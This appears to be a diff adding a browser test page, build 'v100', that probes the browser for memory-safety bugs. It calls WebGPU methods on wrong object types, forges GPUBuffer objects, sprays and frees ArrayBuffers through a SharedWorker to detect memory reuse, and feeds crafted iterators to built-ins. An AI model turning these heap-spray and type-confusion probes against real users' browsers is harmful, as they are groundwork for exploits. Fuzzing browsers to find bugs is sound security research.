@@ -1,0 +1,327 @@
+<!DOCTYPE html>
+<html><head><title>v100 GPU type confusion</title>
+<style>body{background:#000;color:#0f0;font:11px monospace;white-space:pre-wrap;word-break:break-all}</style>
+</head><body>
+<div id="out"></div>
+<script>
+var o = document.getElementById('out');
+var l = '';
+function p(s) { l += s + '\n'; o.textContent = l; }
+p('BUILD:v100 WebGPU type confusion + Cache API + advanced attacks');
+
+// ============================================
+// T1: WebGPU type confusion - call methods on wrong types
+// ============================================
+p('');
+p('=== T1: WebGPU type confusion ===');
+(function() {
+  var targets = [
+    new ArrayBuffer(4096),
+    new Uint8Array(4096),
+    new Float64Array(512),
+    new DataView(new ArrayBuffer(4096)),
+    document.createElement('div'),
+    document.createElement('canvas'),
+    {},
+    [],
+    'string',
+    42,
+    null
+  ];
+  var targetNames = ['ArrayBuffer','Uint8Array','Float64Array','DataView','div','canvas','{}','[]','str','42','null'];
+
+  // Try calling GPUBuffer methods on wrong objects
+  if (typeof GPUBuffer !== 'undefined') {
+    var gpuProto = GPUBuffer.prototype;
+    var methods = ['destroy','unmap'];
+    for (var m = 0; m < methods.length; m++) {
+      var method = methods[m];
+      if (typeof gpuProto[method] !== 'function') continue;
+      for (var t = 0; t < targets.length; t++) {
+        try {
+          gpuProto[method].call(targets[t]);
+          p('T1: GPUBuffer.' + method + '(' + targetNames[t] + ') = OK!!!');
+        } catch(e) { /* expected */ }
+      }
+    }
+    p('T1: GPUBuffer method calls done (no crash)');
+
+    // Try accessing getters
+    var getters = ['size','usage','mapState'];
+    for (var g = 0; g < getters.length; g++) {
+      var getter = getters[g];
+      var desc = Object.getOwnPropertyDescriptor(gpuProto, getter);
+      if (!desc || !desc.get) continue;
+      for (var t = 0; t < targets.length; t++) {
+        try {
+          var val = desc.get.call(targets[t]);
+          p('T1: GPUBuffer.' + getter + '(' + targetNames[t] + ') = ' + val + ' !!!');
+        } catch(e) { /* expected */ }
+      }
+    }
+    p('T1: GPUBuffer getter calls done');
+  }
+
+  // Try GPUQueue methods
+  if (typeof GPUQueue !== 'undefined') {
+    var qProto = GPUQueue.prototype;
+    // writeBuffer takes (buffer, offset, data, dataOffset, size)
+    if (typeof qProto.writeBuffer === 'function') {
+      for (var t = 0; t < targets.length; t++) {
+        try {
+          qProto.writeBuffer.call(targets[t], new ArrayBuffer(16), 0, new Uint8Array(16), 0, 16);
+          p('T1: GPUQueue.writeBuffer(' + targetNames[t] + ') = OK!!!');
+        } catch(e) { /* expected */ }
+      }
+      p('T1: GPUQueue.writeBuffer done');
+    }
+    // submit
+    if (typeof qProto.submit === 'function') {
+      for (var t = 0; t < targets.length; t++) {
+        try {
+          qProto.submit.call(targets[t], []);
+          p('T1: GPUQueue.submit(' + targetNames[t] + ') = OK!!!');
+        } catch(e) { /* expected */ }
+      }
+      p('T1: GPUQueue.submit done');
+    }
+  }
+
+  // Try GPUCommandEncoder methods
+  if (typeof GPUCommandEncoder !== 'undefined') {
+    var ceProto = GPUCommandEncoder.prototype;
+    if (typeof ceProto.finish === 'function') {
+      for (var t = 0; t < targets.length; t++) {
+        try {
+          ceProto.finish.call(targets[t]);
+          p('T1: GPUCommandEncoder.finish(' + targetNames[t] + ') = OK!!!');
+        } catch(e) { /* expected */ }
+      }
+      p('T1: GPUCommandEncoder.finish done');
+    }
+    if (typeof ceProto.copyBufferToBuffer === 'function') {
+      for (var t = 0; t < 5; t++) {
+        try {
+          ceProto.copyBufferToBuffer.call(targets[t], targets[0], 0, targets[0], 0, 256);
+          p('T1: GPUCommandEncoder.copyBuf(' + targetNames[t] + ') = OK!!!');
+        } catch(e) { /* expected */ }
+      }
+    }
+  }
+
+  // Object.create fake GPU objects
+  if (typeof GPUBuffer !== 'undefined') {
+    try {
+      var fake = Object.create(GPUBuffer.prototype);
+      p('T1: fake GPUBuffer created');
+      try { fake.destroy(); p('T1: fake.destroy() OK!!!'); } catch(e) {}
+      try { var s = fake.size; p('T1: fake.size = ' + s + ' !!!'); } catch(e) {}
+      try { fake.unmap(); p('T1: fake.unmap() OK!!!'); } catch(e) {}
+      try {
+        var r = fake.getMappedRange(0, 256);
+        p('T1: fake.getMappedRange = ' + typeof r + ' !!!');
+      } catch(e) {}
+    } catch(e) { p('T1: fake err: ' + e.message.substring(0,60)); }
+  }
+
+  // Prototype pollution on GPU classes
+  if (typeof GPUBuffer !== 'undefined') {
+    try {
+      GPUBuffer.prototype.toString = function() { return '[object GPUBuffer]'; };
+      var fakeStr = Object.create(GPUBuffer.prototype);
+      p('T1: fakeStr.toString() = ' + fakeStr.toString());
+    } catch(e) {}
+  }
+
+  p('T1: all GPU type confusion tests done');
+})();
+
+// ============================================
+// T2: Cache API (without Service Worker)
+// ============================================
+p('');
+p('=== T2: Cache API ===');
+(function() {
+  if (typeof caches === 'undefined') { p('T2: NOT AVAILABLE'); return; }
+
+  try {
+    caches.open('test-cache').then(function(cache) {
+      p('T2: cache opened!');
+
+      // Store a response
+      var resp = new Response('cached data', {headers: {'Content-Type': 'text/plain'}});
+      return cache.put('/test-key', resp).then(function() {
+        p('T2: data cached');
+        return cache.match('/test-key');
+      }).then(function(matched) {
+        if (matched) {
+          return matched.text().then(function(txt) {
+            p('T2: matched! text=' + txt);
+          });
+        } else { p('T2: no match'); }
+      }).then(function() {
+        // Try caching with various content types
+        var ab = new ArrayBuffer(1024);
+        new Uint8Array(ab).fill(0x42);
+        var blobResp = new Response(new Blob([ab]), {headers: {'Content-Type': 'application/octet-stream'}});
+        return cache.put('/binary-key', blobResp);
+      }).then(function() {
+        p('T2: binary cached');
+        return cache.match('/binary-key');
+      }).then(function(matched) {
+        if (matched) {
+          return matched.arrayBuffer().then(function(ab) {
+            var view = new Uint8Array(ab);
+            p('T2: binary match! len=' + ab.byteLength + ' first=' + view[0]);
+          });
+        }
+      }).then(function() {
+        // Large cache entry
+        var big = new ArrayBuffer(1024 * 100); // 100KB
+        new Uint8Array(big).fill(0x43);
+        return cache.put('/big-key', new Response(big));
+      }).then(function() {
+        p('T2: 100KB cached');
+        return cache.keys();
+      }).then(function(keys) {
+        p('T2: total keys=' + keys.length);
+        // Cleanup
+        return caches.delete('test-cache');
+      }).then(function() { p('T2: cache deleted'); });
+
+    }).catch(function(e) { p('T2 err: ' + e.message.substring(0,60)); });
+  } catch(e) { p('T2 err: ' + e.message.substring(0,60)); }
+})();
+
+// ============================================
+// T3: SharedWorker + transfer + GC pressure
+// ============================================
+p('');
+p('=== T3: SharedWorker GC race ===');
+(function() {
+  var code = [
+    'onconnect = function(e) {',
+    '  var port = e.ports[0];',
+    '  port.onmessage = function(m) {',
+    '    if (m.data.type === "spray") {',
+    '      var arrs = [];',
+    '      for (var i = 0; i < m.data.count; i++) {',
+    '        var ab = new ArrayBuffer(m.data.size);',
+    '        var v = new Uint8Array(ab);',
+    '        v.fill(m.data.fill);',
+    '        arrs.push(ab);',
+    '      }',
+    '      port.postMessage({type:"sprayed", count: arrs.length});',
+    '      if (m.data.free) arrs = null;',
+    '    }',
+    '    if (m.data.type === "transferBack") {',
+    '      var ab = new ArrayBuffer(m.data.size);',
+    '      var v = new Uint8Array(ab);',
+    '      for (var i = 0; i < v.length; i++) v[i] = i & 0xFF;',
+    '      port.postMessage({type:"transferBack", buf: ab}, [ab]);',
+    '    }',
+    '  };',
+    '  port.start();',
+    '};'
+  ].join('\n');
+
+  var blob = new Blob([code], {type:'application/javascript'});
+  var url = URL.createObjectURL(blob);
+  var sw = new SharedWorker(url);
+
+  sw.port.onmessage = function(e) {
+    var d = e.data;
+    if (d.type === 'sprayed') p('T3: worker sprayed ' + d.count + ' buffers');
+    if (d.type === 'transferBack') {
+      var v = new Uint8Array(d.buf);
+      p('T3: got transferred buf len=' + d.buf.byteLength + ' v[0]=' + v[0] + ' v[255]=' + v[255]);
+
+      // Immediately spray locally to try to reuse the memory
+      var localArrs = [];
+      for (var i = 0; i < 100; i++) {
+        var la = new ArrayBuffer(d.buf.byteLength);
+        new Uint8Array(la).fill(0xCC);
+        localArrs.push(la);
+      }
+
+      // Check if the transferred buffer was affected
+      var v2 = new Uint8Array(d.buf);
+      var changed = false;
+      for (var i = 0; i < 16; i++) {
+        if (v2[i] !== (i & 0xFF)) { changed = true; break; }
+      }
+      p('T3: after spray, transferred buf changed=' + changed);
+      if (changed) p('T3: !!! MEMORY REUSE DETECTED !!!');
+    }
+  };
+  sw.port.start();
+
+  // Spray in worker, free, then get transfer
+  sw.port.postMessage({type:'spray', count: 200, size: 4096, fill: 0xAA, free: true});
+  setTimeout(function() {
+    sw.port.postMessage({type:'transferBack', size: 4096});
+  }, 200);
+})();
+
+// ============================================
+// T4: Prototype chain attacks on built-in iterators
+// ============================================
+p('');
+p('=== T4: Iterator prototype attacks ===');
+(function() {
+  // Get the hidden %IteratorPrototype%
+  var arrIter = [][Symbol.iterator]();
+  var iterProto = Object.getPrototypeOf(Object.getPrototypeOf(arrIter));
+  p('T4: IteratorPrototype methods: ' + Object.getOwnPropertyNames(iterProto).join(','));
+
+  // Try to poison the iterator protocol
+  var origNext = arrIter.__proto__.next;
+  var callCount = 0;
+
+  // Override Array iterator next()
+  var origArrayIterNext = Array.prototype[Symbol.iterator]().next;
+
+  // Test: Override next to return wrong type
+  try {
+    var fakeIter = {
+      [Symbol.iterator]: function() { return this; },
+      next: function() {
+        callCount++;
+        if (callCount > 10) return {done: true};
+        return {value: new ArrayBuffer(callCount * 100), done: false};
+      }
+    };
+
+    // Spread into array (uses iterator)
+    var result = Array.from(fakeIter);
+    p('T4: custom iter produced ' + result.length + ' items');
+    p('T4: types: ' + result.map(function(x) { return x.constructor.name; }).join(','));
+
+    // Try with TypedArray.from
+    callCount = 0;
+    try {
+      var ta = Uint8Array.from(fakeIter);
+      p('T4: Uint8Array.from(fakeIter) len=' + ta.length);
+    } catch(e) { p('T4: Uint8Array.from err: ' + e.message.substring(0,60)); }
+  } catch(e) { p('T4 err: ' + e.message.substring(0,60)); }
+
+  // Map/Set with poisoned iterator
+  try {
+    callCount = 0;
+    var fakeIter2 = {
+      [Symbol.iterator]: function() { return this; },
+      next: function() {
+        callCount++;
+        if (callCount > 5) return {done: true};
+        // Return [key, value] pairs that change type
+        if (callCount % 2 === 0) return {value: [callCount, new ArrayBuffer(100)], done: false};
+        return {value: [callCount, callCount], done: false};
+      }
+    };
+    var map = new Map(fakeIter2);
+    p('T4: Map from mixed iter size=' + map.size);
+  } catch(e) { p('T4 Map err: ' + e.message.substring(0,60)); }
+})();
+
+setTimeout(function() { p(''); p('=== ALL DONE ==='); }, 5000);
+</script></body></html>
